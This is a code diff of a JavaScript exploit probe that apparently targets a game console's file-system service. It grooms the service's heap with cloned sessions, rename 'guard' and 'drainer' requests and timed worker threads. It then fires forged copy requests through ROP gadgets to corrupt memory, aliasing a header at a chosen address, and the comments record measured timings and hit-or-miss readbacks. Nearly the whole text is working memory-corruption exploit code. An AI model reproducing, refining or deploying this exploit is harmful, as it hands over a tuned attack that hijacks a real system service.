@@ -1,10 +1,13 @@
 /*
- * Solver probe: build N = 1 below the target array, then fire one copy at the floor aim.
+ * Solver probe: build N = 1 below the target array, then sweep the drain composition at the
+ * floor aim.
  *
  * Phase 1 of llm/HEAP-SOLVER-PLAN.md. It runs the whole construction from
- * llm/HANDOFF-PLACEMENT.md (steps 0 to 6), then the solver wave: release, commit, the 64 KiB
- * content read, two guard renames and the trigger, with the aim fixed at 0x340. Unlike the production ladder it fires
- * exactly once, at the only aim that cannot cross the array for any run size.
+ * llm/HANDOFF-PLACEMENT.md (steps 0 to 6), then the solver wave: release, commit, a descending
+ * sweep of drainer renames, two guard renames and the trigger, with the aim fixed at 0x340.
+ * The sweep exists because the class-42 free list's f cannot be read over IPC: the wave drains
+ * it with the largest mix it may need, then steps f down to zero, and the readback is the
+ * verdict. Every attempt uses the only aim that cannot cross the array for any run size.
  *
  * What the log must show, in order:
  *
@@ -19,7 +22,7 @@
  *   5c page filled  -0xFE0           127 children in the permanent's page
  *   5d page release release=~0xCFB0   the block, the fine burst and the parking go together
  *   6 targets       ~10 x 0x1B30     then 0x328E02 at the domain cap
- *   7 wave          dose=page gate=open    a class-42 page carved in the window
+ *   7 wave          sweep f=6..0               a class-42 page carved in the window
  *   7 trigger       reply=0x2eec02
  *   7 readback      aliased          the header landed at 0x1400000
  *
@@ -27,18 +30,17 @@
  * per-object costs, step 4 follows the keep-pages the plan computes from the entry free. The
  * others are byte-exact once the entry reads 0x3A15C0.
  *
- * The dose to look for is `dose=page gate=open`, a dip between 0x1500 and 0x2100: the guards
- * must carve a fresh class-42 page inside the window, because an aim of 0x340 needs the
- * trigger's scratch to be the fifth chunk of the page the guards filled. A `dip=0xCC0` means
- * the guards were served by an older slab, so the scratch sits far from the array and the run
- * is a measured miss. The dose is a note, never a veto: the readback is the verdict, and a miss
+ * The wave's sweep line carries the attempt's f, the drainer and guard parking, the readback
+ * and the action. A `readback=aliased` is the hit. The dose lines are diagnostics: they show
+ * whether the guards carved a fresh class-42 page, but the readback is the verdict, and a miss
  * at 0x340 is a short write, which is safe. A cross is impossible by construction
  * (llm/SOLVER-GUIDELINES.md, ALLOC-19).
  *
- * The trigger fires on its own clock -- the group release, its delay, then the copy -- and the
- * counter reads follow the shot. Reading before it put a payload round trip inside the window,
- * and once the wave's parked requests saturate the service's handler pool that round trip
- * costs milliseconds and lets the guards finish before the copy allocates.
+ * The trigger fires on the payload's poll of the launch bytes -- once every drainer and guard
+ * rename has been handed to the service -- and the counter reads follow the shot. Reading
+ * before it put a payload round trip inside the window, and once the wave's parked requests
+ * saturate the service's handler pool that round trip costs milliseconds and lets the guards
+ * finish before the copy allocates.
  *
  * Usage: npm run send -- --entry examples/probe-solver.mjs <console-ip>
  *        npm run example:probe-solver:logs -- <console-ip>
@@ -50,6 +52,7 @@
 
 import coreRuntime from "../src/core/runtime.mjs";
 import {nulWrites} from "../src/core/helpers/wave.mjs";
+import {decideSweepAction, DRAIN_MAX_F, planDrainComposition} from "./probe-solver-f.mjs";
 
 const {
     allocPage,
@@ -89,7 +92,6 @@ const {
     openFspSession,
     openReservationGroup,
     prepPacket,
-    prepareIpcStorageReadPacket,
     RAW_THREAD_STACK_SIZE,
     read8,
     read32,
@@ -213,7 +215,7 @@ export async function run() {
     note("==============================");
     note("Solver probe: construction and one shot at the floor aim");
     note("==============================");
-    note("Scope: one wave per boot; the copy writes 0x13 bytes into the array on a hit.");
+    note("Scope: one descending sweep per boot; the copy writes 0x13 bytes into the array on a hit.");
 
     const tracker = beginAllocationTracking();
 
@@ -660,11 +662,11 @@ function signedHex(value) {
  * next allocation is what hands the page back. That is why the kick runs before the baseline
  * read: the +0x1000 of the return must not sit in the window the guards are measured in.
  *
- * One gate starts four workers built before the pipeline ran: the commit, the two renames at
- * 0 us and 50 us, and the trigger. The payload watches the guards' start and done bytes from
- * its own thread, so a start posed and a done unset is the witness that a handler still holds
- * its chunks; the trigger's worker then reads the counter twice, parks on its accounting gate,
- * and fires only when the payload's band check accepts the dose.
+ * One gate starts the workers the composition needs, built before the pipeline ran: the
+ * commit, the drainers, the two guards at 0 us and 50 us, and the trigger. The payload polls
+ * the drainer and guard launch bytes from its own thread and fires the trigger once every
+ * rename has been handed to the service; the trigger's worker then sends its seven copy
+ * requests and reads the counter twice. The readback is the verdict.
  */
 
 const WAVE_DIR = "/NS2_PLACE";
@@ -692,22 +694,37 @@ const WAVE_PRIORITY_STEP = WAVE_ORDERED_PRIORITIES ? 1 : 0;
 const TRIGGER_PRIORITY = 0;
 const GUARD_PRIORITY_BASE = 0;
 /*
- * Four renames, released together. Two take exactly the five chunks still free in the class-42
- * slab the wave inherits, so the next two carve a fresh slab: two chunks each fill its first
- * four, and the trigger's copy is the fifth. Eight path chunks live at once is also the shape
- * production reads, `dose=4/4(8ch)`.
+ * Two renames, spread by 50 us: the guard-dose probe's configuration, the only one that read
+ * the full 0xCC0 on this console (live=2/2 three runs out of three, WAVE-21). It is the fork's
+ * own shape. The sweep adds the drainer renames ahead of them; its heaviest composition is
+ * commit + three long drainers + two guards + trigger = seven handlers, which fits the S2
+ * module's twelve-worker pool (ALLOC-13). The earlier five-session reading came from the S1
+ * proxy (WAVE-19).
  *
- * No delays: a sleep inside a pinned worker does not wake in order of its value (measured
- * 2026-12-07: the guards at 0 and 100 us were still in the service while those at 50 and 150 had
- * returned), so simultaneous release is the only way to have all four in flight at once.
+ * The four-guard form this replaces needs seven handlers in flight at once and never held
+ * (parked=1/4 at best on the last three runs whatever the lead, WAVE-24): the guards beyond
+ * the fifth worker either wait in the queue without allocating, or return before the trigger
+ * copies.
  *
- * The first two clone at arm time, the last two when the wave launches: four extra domain
- * objects held across the construction pushed step 6's six opens past the domain table and
- * killed the payload right after 6a.
+ * Both guards clone at arm time; the domain table tolerated it on every 2026-12-07 run.
  */
-const GUARD_DELAYS_NS = [0n, 0n, 0n, 0n];
+const GUARD_DELAYS_NS = [0n, 50000n];
 const GUARDS_CLONED_EARLY = 2;
 const WAVE_GUARDS = GUARD_DELAYS_NS.length;
+/*
+ * The drainers. Four armed renames cover f <= 6: three longs, each holding both 0x301 paths,
+ * and one short whose destination copy falls in class 41 and therefore takes one class-42
+ * chunk instead of two. The sweep launches only the mix its f needs.
+ *
+ * The pad stays armed for the no-drainer form, but it is not launched while the drainers are:
+ * the drainers already spend the free list the pad was there to spend, and a sixth handler
+ * only competes for the service's workers.
+ */
+const USE_DRAINERS = true;
+const WAVE_MAX_DRAINERS = 4;
+const DRAINER_PATH_BYTES = 0x301;
+const DRAINER_SHORT_DEST_BYTES = 0x40;
+const DRAIN_STEP_NS = 50000n;
 /* Snapshots of the two completion bytes while the handlers come in. */
 /*
  * The trigger fires 200 us after the guard gate, on the worker's own sleep, so its request
@@ -718,8 +735,8 @@ const WAVE_GUARDS = GUARD_DELAYS_NS.length;
  */
 /*
  * The trigger fires on a fact, not on a clock: it waits for the flag each guard raises just
- * before its send, so its copy leaves within microseconds of the fourth one rather than after a
- * delay nobody can tune. Production gates its trigger the same way.
+ * before its send, so its copy leaves within microseconds of the last guard rather than after
+ * a delay nobody can tune. Production gates its trigger the same way.
  */
 /*
  * The commit, which the fork and the production both run: its dirty blocks make the save-wide
@@ -728,36 +745,30 @@ const WAVE_GUARDS = GUARD_DELAYS_NS.length;
  * 0x990 or 0x660 when the sends drift apart).
  */
 const RUN_COMMIT = true;
+/*
+ * Post-wave instrumentation only: nothing the verdict depends on touches this. After the wave
+ * the class-42 state holds two all-free slabs -- the head, whose four chunks the guards gave
+ * back, and the page the trigger carved, all five chunks free again. A returned page reads
+ * +0x1000 of free space, and the pipeline's own yield windows never produced one (the head
+ * still served five chunks at the wave), so the probe adds one window, then a demand the freed
+ * pages cannot satisfy: a write past the file's end dirties a fresh 0x4000 block, a region-B
+ * carve invisible to the counter. Only a deferred return that demand materialises can show.
+ */
+const RUN_HEAD_RETURN_PROBE = true;
+const HEAD_PROBE_WINDOW_MS = 40;
 const COMMIT_CMD = 10;
 /*
- * The charge is one IFile::Write, sent from a worker so it is still on the medium when the
- * guards queue. Production writes 7 MiB that way (src/core/ipc/scratch.js, config
- * DIRTY_FILE_SIZE) because its commit is what holds the save; here the write itself is what
- * holds it, and 7 MiB measured 58 ms against a window of about five. One MiB measures 11 ms,
- * which still covers the release lead, the guard renames and the trigger, and it leaves 6 MiB
- * of heap and most of the mount's ~8 MiB dirty cap free.
+ * One byte per 0x4000 block, 64 distinct blocks: eight dirtied at arm, which only pre-warm the
+ * cache, and 56 inside the wave, which cmd 10 then flushes. The block count is what the hold
+ * scales with; one dirty block measured 0.3 ms, the full set measured 14.6 ms (WAVE-21).
  */
 const COMMIT_FILE_BYTES = 0x100000;
+const COMMIT_BLOCK_STRIDE = 0x4000;
+const COMMIT_ARM_WRITES = 8;
+const COMMIT_WAVE_WRITES = 56;
 const COMMIT_PATH = WAVE_DIR + "/commit";
 const GATE_COMMIT_RELEASE = 0x420;
 const GATE_COMMIT_LAUNCHED = 0x428;
-/* Production's W1: a 64 KiB read on the content storage, in flight with the commit. */
-const GATE_LOAD_RELEASE = 0x430;
-const GATE_LOAD_LAUNCHED = 0x438;
-const START_LOAD = 0x568;
-const DONE_LOAD = 0x570;
-/*
- * The load that has to be in flight when the guards arrive is the 7 MiB write itself. Measured
- * from the payload it takes 59 ms and is flushed by the time it returns, so the commit finds
- * nothing and the guards never wait. Sent from a worker, the same request is still on the
- * medium when the renames queue, which is the only operation this mount has been seen to hold
- * that long.
- */
-const GATE_CHARGE_RELEASE = 0x440;
-const GATE_CHARGE_LAUNCHED = 0x448;
-const START_CHARGE = 0x578;
-const DONE_CHARGE = 0x580;
-const LOAD_READ_BYTES = 0x10000;
 const START_COMMIT = 0x530;
 const DONE_COMMIT = 0x538;
 /*
@@ -792,6 +803,11 @@ const SCRATCH_FILL = 6;
 const TRIGGER_AIM = 0x340;
 const TRIGGER_HEADER_BYTES = 0x12;
 const TRIGGER_PATH_BYTES = TRIGGER_AIM + TRIGGER_HEADER_BYTES + 1;
+/*
+ * The trigger's request template stride, the same 0x80 the commit's table uses: one immutable
+ * request per nul-write segment, restored by the frame before every send.
+ */
+const TRIGGER_TEMPLATE_STRIDE = 0x80;
 
 /*
  * The production header, verbatim from config.CACHE_ALIAS_PREFIX: the entry's logical offset
@@ -812,20 +828,23 @@ const DONE_TRIGGER = 0x528;
 const START_TRIGGER = 0x550;
 
 /*
- * The commit's frame steps. Two ticks bracket the send, and the frame stores every step's
- * return value, so the commit is timed from the inside instead of from the payload's polling
- * slice, which a one or two millisecond empty commit is short enough to hide in.
+ * One immutable request per dirty block, 0x80 bytes each: 64 blocks is 0x2000, one page. A
+ * request packet is good for exactly one send -- the service writes its reply back into the
+ * same buffer, so the second send of a packet is malformed and answers 0x25a0b. The frame
+ * measured w1=0x0 wN=0x25a0b, one real write out of 56. Every send therefore restores its
+ * request from this table first, the same way a relaunched worker restores its frame from the
+ * backup, and the offset word is baked into each entry instead of patched at send time.
  */
-const COMMIT_TICK_BEFORE = 3;
-const COMMIT_SEND_STEP = 4;
-const COMMIT_TICK_AFTER = 5;
-/* The load and charge frames have the same shape, so their ticks sit at the same indices. */
-const LOAD_TICK_BEFORE = COMMIT_TICK_BEFORE;
-const LOAD_SEND_STEP = COMMIT_SEND_STEP;
-const LOAD_TICK_AFTER = COMMIT_TICK_AFTER;
-const CHARGE_TICK_BEFORE = COMMIT_TICK_BEFORE;
-const CHARGE_SEND_STEP = COMMIT_SEND_STEP;
-const CHARGE_TICK_AFTER = COMMIT_TICK_AFTER;
+const COMMIT_BLOCKS = 64;
+const COMMIT_TEMPLATE_STRIDE = 0x80;
+const COMMIT_REQUEST_BYTES = COMMIT_TEMPLATE_STRIDE * COMMIT_BLOCKS;
+
+/*
+ * The commit's frame steps. The frame stores every step's return value, so the commit is timed
+ * from the inside instead of from the payload's polling slice. The tick pair brackets the 56
+ * writes and the cmd 10, so the hold reads as the whole sequence; the other indexes are derived
+ * from the built steps and carried on the commit object rather than hardcoded.
+ */
 
 /* Set right before a guard's send, so "not finished" and "not started" stay distinct. */
 const START_GUARD_BASE = 0x590;
@@ -838,21 +857,29 @@ const GATE_GUARD_LAUNCHED_BASE = 0x5c0;
  * so by then all four are set and it would block until its 5 s timeout (measured 2026-12-07).
  */
 const FIRE_GATE = 0x5e0;
-/* Poll step and bound for the four launch bytes: 20 us, so the copy leaves that soon after. */
+/* Poll step and bound for the guard launch bytes: 20 us, so the copy leaves that soon after. */
 const FIRE_POLL_NS = 20000n;
 const FIRE_POLL_SLICES = 100;
 /*
- * The pad: one CreateFile, a write, so it parks behind the charge like a rename but takes a
- * single path chunk. Four renames hold eight, which is the five chunks of the inherited slab
- * plus three of a fresh page: the trigger then takes that page's fourth chunk and misses
- * (measured 2026-12-07, post=0x1cf0). The pad's ninth chunk leaves the page's fifth for the
- * trigger, which is d = 0x340.
+ * The pad: one CreateFile, a write, so it parks behind the commit's writes like a rename but
+ * takes a single path chunk. Two guards hold the four chunks the head class-42 slab still has
+ * free; the pad's fifth is what makes the trigger's request the one that carves, and where
+ * that carve lands is the question the readback answers.
  */
 const GATE_PAD_RELEASE = 0x600;
 const START_PAD = 0x608;
 const DONE_PAD = 0x610;
 const PAD_SEND_STEP = 2;
 const PAD_LEAD_NS = 50000n;
+/*
+ * The drainer signals, one release gate plus three byte ranges: started, done (copied by the
+ * trigger after its copy, like the guards') and launched (set just before the send, which the
+ * payload polls before it releases the guards).
+ */
+const GATE_DRAINER_RELEASE = 0x3f0;
+const DRAIN_START_BASE = 0x620;
+const DRAIN_DONE_BASE = 0x660;
+const GATE_DRAINER_LAUNCHED_BASE = 0x6a0;
 const WAVE_SETTLE_NS = 2000000n;
 /*
  * The reference's releaseSettleDelayNs, in milliseconds, spent by yielding to the game loop
@@ -914,10 +941,11 @@ function waveMarkDone(address) {
  * `buildDomainRenamePacket` on the other side boxes the same request in a domain header; both
  * forms charge 0x640 for one rename when measured inline, so the dose does not depend on it.
  */
-function buildGuardPacket(packet, source, destination) {
+function buildGuardPacket(packet, source, destination, sourceBytes = PATH_BYTES,
+                          destinationBytes = PATH_BYTES) {
     prepPacket(packet, (4 | (2 << 16)) >>> 0, 8, [[32, CMIF_MAGIC], [40, RENAME_CMD]]);
-    writeXDesc(packet, 8, source, PATH_BYTES);
-    writeXDesc(packet, 16, destination, PATH_BYTES, 1);
+    writeXDesc(packet, 8, source, sourceBytes);
+    writeXDesc(packet, 16, destination, destinationBytes, 1);
     applyCmifContext(packet, 9);
 }
 
@@ -942,33 +970,25 @@ function buildTriggerPacket(packet, source, length) {
 }
 
 /*
- * The descriptor's first word carries the size in its upper half. The seven requests share one
- * packet and one buffer, so only this word is rewritten between sends, from the wave thread.
- */
-function triggerLengthWord(source, length) {
-    const addr3235 = Number((source >> 32n) & 0xFn);
-    const addr3638 = Number((source >> 36n) & 0x7n);
-
-    return BigInt(((length << 16) | (addr3638 << 6) | (addr3235 << 12)) >>> 0);
-}
-
-/*
  * The copy plan, taken from the production wave: nulWrites splits the header into one request
  * per zero byte, longest first, and configurePayload puts the filler, the `/..\` prefix, the
  * step bytes at the marker and the NUL that terminates the copy right after them. Each request
  * therefore copies exactly up to its own NUL, which is what writes the zero.
  */
-function buildTriggerWrites(packet, source) {
+function buildTriggerWrites(packet, source, templates) {
     const steps = [];
+    let index = 0;
 
     for (const step of nulWrites(TRIGGER_ALIAS_PREFIX)) {
         const terminator = TRIGGER_AIM + step.bytes.length;
 
+        steps.push({fn: GADGET_MEMCPY,
+            args: [packet, templates + BigInt(index * TRIGGER_TEMPLATE_STRIDE),
+                BigInt(TRIGGER_TEMPLATE_STRIDE), 0n]});
         steps.push({fn: F_SignalToAddress,
             args: [source + BigInt(terminator), 0n, 1n, 0n]});
-        steps.push({fn: F_SignalToAddress,
-            args: [packet + 8n, triggerLengthWord(source, terminator + 1), 0n, 0x7FFFFFFFn]});
         steps.push(waveSend(packet));
+        index++;
     }
 
     return steps;
@@ -1064,9 +1084,39 @@ function launchWaveWorker(worker, handle) {
 }
 
 /*
+ * Count how many of one role's launch bytes are set. The payload polls these from its own
+ * memory, so the loop costs the file system nothing.
+ */
+function countLaunched(signal, base, count) {
+    let launched = 0;
+
+    for (let index = 0; index < count; index++) {
+        if (Number(read8(signal + BigInt(base + index * 8))) & 0xff) {
+            launched++;
+        }
+    }
+
+    return launched;
+}
+
+/* The armed drainers a composition needs: its long drainers first, then the short one. */
+function selectDrainers(drainers, plan) {
+    const longDrainers = drainers.filter(drainer => !drainer.short)
+        .slice(0, plan.longDrainers);
+    let shortDrainers = [];
+
+    if (plan.shortDrainers > 0) {
+        shortDrainers = drainers.filter(drainer => drainer.short)
+            .slice(0, plan.shortDrainers);
+    }
+
+    return longDrainers.concat(shortDrainers);
+}
+
+/*
  * Everything the wave needs. The frames, stacks and packets are payload-side pages, so the FS
- * heap never sees them; the two session clones are not free there, each costs 0x1c0, which is
- * why they are taken before the pipeline shapes anything rather than inside the window.
+ * heap never sees them; the session clones are not free there, each costs 0x1c0, which is why
+ * they are all taken before the pipeline shapes anything rather than inside the window.
  */
 function preparePlacementWave(readerSession) {
     const mount = getMountHandle("save");
@@ -1131,6 +1181,62 @@ function preparePlacementWave(readerSession) {
     }
 
     /*
+     * The drainers. Long drainers run the same 0x301 rename the guards do, so each holds two
+     * class-42 chunks for the length of its handler. The last one is short: its destination
+     * path stays below 0x2FF, so that copy falls in class 41 and the rename takes a single
+     * class-42 chunk. The clones are deferred to wave time (handle = 1 placeholder), the same
+     * way the late guards work: six domain objects held across the construction overflow the
+     * domain table and kill step 6, but after step 6 the slots are free.
+     */
+    const drainers = [];
+
+    for (let index = 0; index < WAVE_MAX_DRAINERS; index++) {
+        const short = index === WAVE_MAX_DRAINERS - 1;
+        const handle = 1;
+        const source = allocPage(DRAINER_PATH_BYTES + 0x100);
+        const destination = allocPage(DRAINER_PATH_BYTES + 0x100);
+        const packet = allocPage(0x2000);
+        const path = normalizedPath(WAVE_DIR + "/drain" + index, PATH_CHARS);
+
+        if (!source || !destination || !packet) {
+            drainers.forEach(drainer => {
+                if (drainer.handle !== 1) {
+                    closeHandle(drainer.handle);
+                }
+            });
+            guards.forEach(guard => closeHandle(guard.handle));
+            return failure("setup", "drainer " + index + " could not be allocated");
+        }
+
+        writeStr(source, path);
+
+        if (short) {
+            writeStr(destination, normalizedPath("/drain", DRAINER_SHORT_DEST_BYTES - 1));
+        } else {
+            writeStr(destination, path.slice(0, -1) + "x");
+        }
+
+        const sourceBytes = DRAINER_PATH_BYTES;
+        const destinationBytes = short ? DRAINER_SHORT_DEST_BYTES : DRAINER_PATH_BYTES;
+
+        buildGuardPacket(packet, source, destination, sourceBytes, destinationBytes);
+
+        const started = signal + BigInt(DRAIN_START_BASE + index * 8);
+        const done = signal + BigInt(DRAIN_DONE_BASE + index * 8);
+        const worker = makeWaveWorker([
+            waveWait(signal + BigInt(GATE_DRAINER_RELEASE)),
+            waveSleep(DRAIN_STEP_NS * BigInt(index)),
+            waveMarkDone(started),
+            waveMarkDone(signal + BigInt(GATE_DRAINER_LAUNCHED_BASE + index * 8)),
+            waveSend(packet),
+            waveMarkDone(done)
+        ], [4], waveScheduling(scheduling, GUARD_PRIORITY_BASE + index));
+
+        drainers.push({index, short, handle, source, destination, packet, sourceBytes,
+            destinationBytes, started, done, worker});
+    }
+
+    /*
      * The readback needs a storage handle, not a domain object id: the step 6 targets live in
      * the arena's domain table, and ipcStorageRead sends on a session. This one costs 0x1B30
      * in the FS heap, so it is opened before the pipeline shapes anything.
@@ -1138,34 +1244,38 @@ function preparePlacementWave(readerSession) {
     const candidate = openContentStorage(readerSession);
 
     if (!candidate) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
         guards.forEach(guard => closeHandle(guard.handle));
         return failure("setup", "the readback storage could not be opened");
     }
 
     /*
-     * The commit's own session, scratch directory and dirty file. The dirty blocks are written
-     * here, before the shaping, so their block cache is part of the heap the pipeline builds
-     * on; the commit inside the wave is what flushes them and holds the save mutex.
+     * The commit's own session, scratch directory and dirty file. Eight of the 64 dirty
+     * blocks are written here, in the ordinary phase, so their block cache is part of the
+     * heap the pipeline builds on; the commit worker writes the other 56 inside the wave,
+     * where the fork measured the save-wide mutex held for 14.6 ms.
      */
     const commitHandle = RUN_COMMIT ? cloneObject(mount.handle, mount.objId) : 0;
     const commitPacket = RUN_COMMIT ? allocPage(0x2000) : 0;
     /*
-     * The whole dirty file in one buffer, as production allocates it: DIRTY_FILE_SIZE plus one
-     * page of margin, filled with 0x66.
+     * The one-byte source every dirty write copies, on its own page: each write dirties a
+     * distinct 0x4000 block, and it is the block count that holds the mutex, not the bytes.
      */
-    const commitSource = RUN_COMMIT ? allocPage(COMMIT_FILE_BYTES + 0x2000) : 0;
+    const commitSource = RUN_COMMIT ? allocPage(0x1000) : 0;
     let commit = null;
 
     if (RUN_COMMIT && commitSource) {
-        call_rop(GADGET_MEMSET, commitSource, 0x66n, BigInt(COMMIT_FILE_BYTES));
+        call_rop(GADGET_MEMSET, commitSource, 0x66n, 0x1000n);
     }
 
     if (RUN_COMMIT && !commitSource) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
         guards.forEach(guard => closeHandle(guard.handle));
-        return failure("dirty", "no payload buffer for the 7 MiB dirty write");
+        return failure("dirty", "no payload buffer for the dirty writes");
     }
 
     if (RUN_COMMIT && !commitHandle) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
         guards.forEach(guard => closeHandle(guard.handle));
         return failure("setup", "the commit session could not be cloned");
     }
@@ -1173,9 +1283,9 @@ function preparePlacementWave(readerSession) {
     let created = 0;
     let armCommit = -1;
     let armCommitMs = -1;
-    let load = null;
-    let charge = null;
-    let chargeFile = 0;
+    let commitFile = 0;
+    let commitWritePacket = 0;
+    let commitRequests = 0;
 
     if (RUN_COMMIT) {
         ipcDeleteDirectoryRecursively(commitHandle, WAVE_DIR);
@@ -1225,6 +1335,7 @@ function preparePlacementWave(readerSession) {
     }
 
     if (RUN_COMMIT && created !== 0) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
         guards.forEach(guard => closeHandle(guard.handle));
         closeHandle(commitHandle);
         return failure("dirty", "the commit file could not be created (" + hex(created) + ")");
@@ -1264,68 +1375,97 @@ function preparePlacementWave(readerSession) {
         }
     }
 
-    if (RUN_COMMIT) {
-        buildCommitPacket(commitPacket);
-
-        commit = makeWaveWorker([
-            waveWait(signal + BigInt(GATE_COMMIT_RELEASE)),
-            waveMarkDone(signal + BigInt(START_COMMIT)),
-            {fn: F_SignalToAddress, args: [signal + BigInt(GATE_COMMIT_LAUNCHED), 1n, 0n, 0x7FFFFFFFn]},
-            waveTick(),
-            waveSend(commitPacket),
-            waveTick(),
-            waveMarkDone(signal + BigInt(DONE_COMMIT))
-        ], [COMMIT_SEND_STEP], waveScheduling(scheduling, 0));
-    }
-
     /*
-     * The charge: the 7 MiB write, sent from a raw worker so it is still in flight when the
-     * guards queue. The file handle is opened here and stays open until the wave is over; the
-     * worker only carries the packet.
+     * The dirty file's handle, plus the eight arm writes that pre-warm the block cache before
+     * the shaping touches anything. The wave's 56 writes and the cmd 10 go through the same
+     * handle from the commit worker's frame.
      */
-    let chargePacket = 0;
-
     if (RUN_COMMIT && created === 0) {
-        chargeFile = ipcOpenFile(commitHandle, COMMIT_PATH, 3);
-        chargePacket = allocPage(0x2000);
+        commitFile = ipcOpenFile(commitHandle, COMMIT_PATH, 3);
+        commitWritePacket = allocPage(0x2000);
+        commitRequests = allocPage(COMMIT_REQUEST_BYTES);
 
-        if (chargeFile && chargePacket) {
-            buildWritePacket(chargePacket, commitSource, 0, COMMIT_FILE_BYTES);
+        if (commitFile && commitWritePacket && commitRequests) {
+            /*
+             * Build the table, then use it for the arm writes too: with 64 entries the first
+             * eight cover the pre-warm and the rest cover the wave, so one loop builds every
+             * request the commit will ever send.
+             */
+            for (let index = 0; index < COMMIT_BLOCKS; index++) {
+                buildWritePacket(commitWritePacket, commitSource, index * COMMIT_BLOCK_STRIDE, 1);
+                call_rop(GADGET_MEMCPY, commitRequests + BigInt(index * COMMIT_TEMPLATE_STRIDE),
+                         commitWritePacket, BigInt(COMMIT_TEMPLATE_STRIDE));
+            }
 
-            charge = makeWaveWorker([
-                waveWait(signal + BigInt(GATE_CHARGE_RELEASE)),
-                waveMarkDone(signal + BigInt(START_CHARGE)),
-                {fn: F_SignalToAddress, args: [signal + BigInt(GATE_CHARGE_LAUNCHED), 1n, 0n, 0x7FFFFFFFn]},
-                waveTick(),
-                waveSend(chargePacket),
-                waveTick(),
-                waveMarkDone(signal + BigInt(DONE_CHARGE))
-            ], [CHARGE_SEND_STEP], waveScheduling(scheduling, 0));
+            for (let index = 0; index < COMMIT_ARM_WRITES; index++) {
+                call_rop(GADGET_MEMCPY, commitWritePacket,
+                         commitRequests + BigInt(index * COMMIT_TEMPLATE_STRIDE),
+                         BigInt(COMMIT_TEMPLATE_STRIDE));
+                sendIPC(commitFile, commitWritePacket);
+            }
         }
     }
 
+    if (RUN_COMMIT && created === 0 && (!commitFile || !commitWritePacket || !commitRequests)) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
+        guards.forEach(guard => closeHandle(guard.handle));
+
+        if (commitFile) {
+            closeHandle(commitFile);
+        }
+
+        closeHandle(commitHandle);
+        return failure("setup", "the dirty file could not be opened");
+    }
+
     /*
-     * Production's W1. A 64 KiB IStorage::Read on the content storage, sent from a raw worker
-     * while the commit takes the save mutex: this is the load the guards queue behind in the
-     * production wave (src/core/steps/setup.mjs builds REQ[1] the same way). The read itself
-     * also has to be in flight when the guards arrive, so its duration is measured with the
-     * same two ticks the commit carries.
+     * The commit worker: 56 real writes, then cmd 10. Each write restores its request from the
+     * table first, so all 56 reach the service and dirty 56 distinct blocks; cmd 10 then
+     * flushes them.
+     *
+     * The launched signal sits BEFORE the write burst, not after it. Parking comes from the
+     * request queue that burst builds, not from cmd 10: released at the end of the burst the
+     * renames arrive at cmd 10 with eleven workers free and are served before the trigger
+     * copies (parked=0/5, launched=84 slices, 2026-07-05). Released at its start they queue
+     * behind 56 requests, which is what the fork's wave measures. The two ticks bracket the
+     * whole sequence.
      */
-    let loadPacket = 0;
+    if (RUN_COMMIT && commitFile && commitWritePacket && commitRequests) {
+        buildCommitPacket(commitPacket);
 
-    if (RUN_COMMIT && candidate) {
-        loadPacket = allocPage(0x2000);
-        prepareIpcStorageReadPacket(loadPacket, 0, LOAD_READ_BYTES, allocPage(LOAD_READ_BYTES));
+        const commitSteps = [
+            waveWait(signal + BigInt(GATE_COMMIT_RELEASE)),
+            waveMarkDone(signal + BigInt(START_COMMIT)),
+            {fn: F_SignalToAddress, args: [signal + BigInt(GATE_COMMIT_LAUNCHED), 1n, 0n, 0x7FFFFFFFn]},
+            waveTick()
+        ];
+        const tickBeforeStep = commitSteps.length - 1;
 
-        load = makeWaveWorker([
-            waveWait(signal + BigInt(GATE_LOAD_RELEASE)),
-            waveMarkDone(signal + BigInt(START_LOAD)),
-            {fn: F_SignalToAddress, args: [signal + BigInt(GATE_LOAD_LAUNCHED), 1n, 0n, 0x7FFFFFFFn]},
-            waveTick(),
-            waveSend(loadPacket),
-            waveTick(),
-            waveMarkDone(signal + BigInt(DONE_LOAD))
-        ], [LOAD_SEND_STEP], waveScheduling(scheduling, 0));
+        for (let index = 0; index < COMMIT_WAVE_WRITES; index++) {
+            const request = commitRequests +
+                BigInt((COMMIT_ARM_WRITES + index) * COMMIT_TEMPLATE_STRIDE);
+
+            commitSteps.push({fn: GADGET_MEMCPY,
+                args: [commitWritePacket, request, BigInt(COMMIT_TEMPLATE_STRIDE), 0n]});
+            commitSteps.push(waveSend(commitWritePacket));
+        }
+
+        commitSteps.push(waveSend(commitPacket));
+        commitSteps.push(waveTick());
+        commitSteps.push(waveMarkDone(signal + BigInt(DONE_COMMIT)));
+
+        const commitSends = commitSteps
+            .map((step, index) => (step.fn === IPC_SEND_DISPATCHER ? index : -1))
+            .filter(index => index >= 0);
+
+        commit = makeWaveWorker(commitSteps, commitSends, waveScheduling(scheduling, 0));
+        commit.tickBefore = tickBeforeStep;
+        commit.tickAfter = commitSteps.length - 2;
+        commit.sendStep = commitSteps.length - 3;
+        commit.writeFirst = commitSends[0];
+        commit.writeLast = commitSends[Math.max(0, commitSends.length - 2)];
+        commit.sendHandles = commitSends.map(index =>
+            index === commit.sendStep ? commitHandle : commitFile);
     }
 
     const triggerPacket = allocPage(0x2000);
@@ -1333,6 +1473,7 @@ function preparePlacementWave(readerSession) {
     const triggerHandle = cloneObject(mount.handle, mount.objId);
 
     if (!triggerHandle) {
+        drainers.forEach(drainer => closeHandle(drainer.handle));
         guards.forEach(guard => closeHandle(guard.handle));
         return failure("setup", "the trigger session could not be cloned");
     }
@@ -1355,7 +1496,34 @@ function preparePlacementWave(readerSession) {
         write8(triggerSource + BigInt(TRIGGER_AIM + index), BigInt(byte));
     }
 
-    buildTriggerPacket(triggerPacket, triggerSource, TRIGGER_PATH_BYTES - 1);
+    /*
+     * One immutable request per nul-write segment, built here and stored in a template table:
+     * a request packet carries its service reply after one send, so the frame restores each
+     * request from its table before sending it. The single-packet form delivered exactly one
+     * request out of seven (trig=0x0,0x25a0b x6, measured 2026-12-08) and the forged header
+     * kept its 0x42 filler where it needs zeros. Each template bakes its segment's descriptor
+     * length, so the frame only writes the segment's terminating NUL in the path buffer.
+     */
+    const triggerCopies = nulWrites(TRIGGER_ALIAS_PREFIX);
+    const triggerTemplates = allocPage(triggerCopies.length * TRIGGER_TEMPLATE_STRIDE);
+    const triggerHeaderBytes = TRIGGER_ALIAS_PREFIX.length;
+    const triggerHeaderTemplate = allocPage(triggerHeaderBytes);
+
